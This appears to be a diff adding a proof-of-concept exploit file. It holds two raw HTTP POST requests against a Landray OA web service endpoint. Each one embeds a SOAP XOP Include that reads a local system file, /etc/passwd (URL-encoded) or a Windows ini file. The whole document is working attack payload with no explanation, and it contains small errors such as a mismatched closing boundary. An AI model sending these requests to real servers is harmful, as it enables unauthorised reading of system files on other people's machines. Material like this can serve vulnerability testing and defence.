@@ -1,0 +1,30 @@
+POST /sys/webservice/thirdImSyncForKKWebService HTTP/1.1
+Host:
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/34.0.1847.137 Safari/4E423F
+Connection: close
+Content-Length: 633
+Content-Type: multipart/related; boundary=aic4ddii0acc4ogaqgha
+Accept-Encoding: gzip, deflate, br
+ 
+--aic4ddii0acc4ogaqgha
+Content-Disposition: form-data; name="message"
+Content-Type: text/plain; charset=ISO-8859-1 Content-Transfer-Encoding: 8bit
+ 
+<soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/%22 xmlns:web="http://webservice.kk.im.third.kmss.landray.com/%22> <soapenv:Header/> <soapenv:Body> <web:getTodo> <arg0> <otherCond>1</otherCond> <pageNo>1</pageNo> <rowSize>1</rowSize> <targets>1</targets> <type><xop:Include xmlns:xop="http://www.w3.org/2004/08/xop/include%22 href="file:///e%74c%2fpa%73%73wd"/></type> </arg0> </web:getTodo> </soapenv:Body> </soapenv:Envelope>
+--aic4ddii0acc4ogaqgha--
+ 
+ 
+POST /sys/webservice/thirdImSyncForKKWebService HTTP/1.1
+Host:
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/34.0.1847.137 Safari/4E423F
+Connection: close
+Content-Length: 632
+Content-Type: multipart/related; boundary=aic4ddii0acc4ogaqgha
+Accept-Encoding: gzip, deflate, br
+ 
+--aic4ddii0acc4ogaqgha
+Content-Disposition: form-data; name="message"
+Content-Type: text/plain; charset=ISO-8859-1 Content-Transfer-Encoding: 8bit
+ 
+<soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/%22 xmlns:web="http://webservice.kk.im.third.kmss.landray.com/%22> <soapenv:Header/> <soapenv:Body> <web:getTodo> <arg0> <otherCond>1</otherCond> <pageNo>1</pageNo> <rowSize>1</rowSize> <targets>1</targets> <type><xop:Include xmlns:xop="http://www.w3.org/2004/08/xop/include%22 href="file:///c:windows/win.in"/></type> </arg0> </web:getTodo> </soapenv:Body> </soapenv:Envelope>
+--aaic4ddii0acc4ogaqgha--
